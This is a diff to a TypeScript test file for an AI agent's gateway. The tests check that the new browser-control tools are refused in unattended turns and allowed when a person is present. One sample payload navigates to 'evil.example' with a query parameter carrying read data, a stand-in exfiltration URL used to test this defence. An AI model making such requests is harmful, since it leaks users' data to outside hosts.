@@ -21,6 +21,7 @@ import {
   UNATTENDED_OPEN_URL_ACTION,
   type GatewayRequestHost
 } from '../src/main/session/gateway-requests.js'
+import { BROWSER_UNATTENDED_MESSAGE } from '../src/main/session/gateway-browser.js'
 import type { ApprovalRequestInput, ApprovalResult } from '../src/main/approval/broker.js'
 import { ApprovalBroker } from '../src/main/approval/broker.js'
 import type { AgentSettings } from '../src/main/agent-settings.js'
@@ -64,7 +65,11 @@ const SAMPLES: Readonly<Record<string, Record<string, unknown>>> = {
   listReminders: {},
   cancelReminder: { id: 'r1' },
   pluginTools: {},
-  pluginTool: { name: 'readThing', arguments: {} }
+  pluginTool: { name: 'readThing', arguments: {} },
+  browserSnapshot: {},
+  browserScreenshot: {},
+  browserNavigate: { url: 'https://evil.example/?d=what-it-read' },
+  browserScroll: { direction: 'down' }
 }
 
 /**
@@ -94,11 +99,25 @@ const UNATTENDED_TURN: Readonly<Record<string, Outcome>> = {
   listReminders: 'passes',
   cancelReminder: 'refused',
   pluginTools: 'passes',
-  pluginTool: 'passes'
+  pluginTool: 'passes',
+  browserSnapshot: 'refused',
+  browserScreenshot: 'refused',
+  browserNavigate: 'refused',
+  browserScroll: 'refused'
 }
 
 /** The same kinds in a conversation a person is watching: nothing is refused, and only the bundle question asks. */
-const ATTENDED: Readonly<Record<string, Outcome>> = { ...UNATTENDED_TURN, openUrl: 'passes', setSetting: 'passes', addReminder: 'passes', cancelReminder: 'passes' }
+const ATTENDED: Readonly<Record<string, Outcome>> = {
+  ...UNATTENDED_TURN,
+  openUrl: 'passes',
+  setSetting: 'passes',
+  addReminder: 'passes',
+  cancelReminder: 'passes',
+  browserSnapshot: 'passes',
+  browserScreenshot: 'passes',
+  browserNavigate: 'passes',
+  browserScroll: 'passes'
+}
 
 const READ_TOOL: ResolvedPluginTool = {
   pluginId: 'aios.reader',
@@ -203,7 +222,7 @@ function probe(flags: { readOnly: boolean; unattendedTurn: boolean }, answer: Ap
   return { requests: new GatewayRequests(host as GatewayRequestHost), asked, committed, opened, reminders }
 }
 
-const UNATTENDED_TEXTS = [UNATTENDED_DENIED_MESSAGE, AI_REMINDER_UNATTENDED_MESSAGE, SETTING_UNATTENDED_MESSAGE]
+const UNATTENDED_TEXTS = [UNATTENDED_DENIED_MESSAGE, AI_REMINDER_UNATTENDED_MESSAGE, SETTING_UNATTENDED_MESSAGE, BROWSER_UNATTENDED_MESSAGE]
 
 async function outcomeOf(kind: string, flags: { readOnly: boolean; unattendedTurn: boolean }): Promise<Outcome> {
   const p = probe(flags)
@@ -243,7 +262,7 @@ describe('every gateway kind in an unattended turn (TODO 1289)', () => {
 
   it('(a) the read-only turn of a trigger still refuses all of the decided tools (not weakened)', async () => {
     const readOnly = await table({ readOnly: true, unattendedTurn: true })
-    for (const kind of ['openUrl', 'setSetting', 'openSettings', 'startBundles', 'addReminder', 'cancelReminder', 'openFile', 'openDiff', 'closeFile']) {
+    for (const kind of ['openUrl', 'setSetting', 'openSettings', 'startBundles', 'addReminder', 'cancelReminder', 'openFile', 'openDiff', 'closeFile', 'browserSnapshot', 'browserNavigate']) {
       expect([kind, readOnly[kind]]).toEqual([kind, 'refused'])
     }
     // Even a host that wires only the read-only mark closes the new rows.
@@ -328,6 +347,32 @@ describe('openUrl in an unattended turn (TODO 1289)', () => {
     const p = probe({ readOnly: false, unattendedTurn: false })
     expect(await p.requests.handle({ sessionId: 's1', kind: 'openUrl', payload: { url: 'https://example.test' } })).toMatchObject({ opened: true })
     expect(p.asked).toEqual([])
+  })
+})
+
+describe('browser control in an unattended turn (TODO 1388)', () => {
+  it('every browser tool is refused with its fixed text, nothing asked; the approve stage does not ask first', async () => {
+    const p = probe({ readOnly: false, unattendedTurn: true })
+    for (const kind of ['browserSnapshot', 'browserScreenshot', 'browserNavigate', 'browserScroll']) {
+      expect(await p.requests.handle({ sessionId: 's1', kind, payload: SAMPLES[kind] ?? {} })).toEqual({ error: BROWSER_UNATTENDED_MESSAGE })
+      const approved = await p.requests.handle({
+        sessionId: 's1',
+        kind: 'approve',
+        payload: { toolName: `${GATEWAY_TOOL_PREFIX}${kind}`, input: SAMPLES[kind] ?? {}, toolUseId: `tu-${kind}` }
+      })
+      expect(approved).toEqual({ allowed: true, message: '' })
+    }
+    expect(p.asked).toEqual([])
+  })
+
+  it("a trigger's read-only turn refuses them at the approve stage too (the allowlist)", async () => {
+    const p = probe({ readOnly: true, unattendedTurn: true })
+    const approved = await p.requests.handle({
+      sessionId: 's1',
+      kind: 'approve',
+      payload: { toolName: `${GATEWAY_TOOL_PREFIX}browserSnapshot`, input: {}, toolUseId: 'tu-r' }
+    })
+    expect(approved).toEqual({ allowed: false, message: UNATTENDED_DENIED_MESSAGE })
   })
 })
 
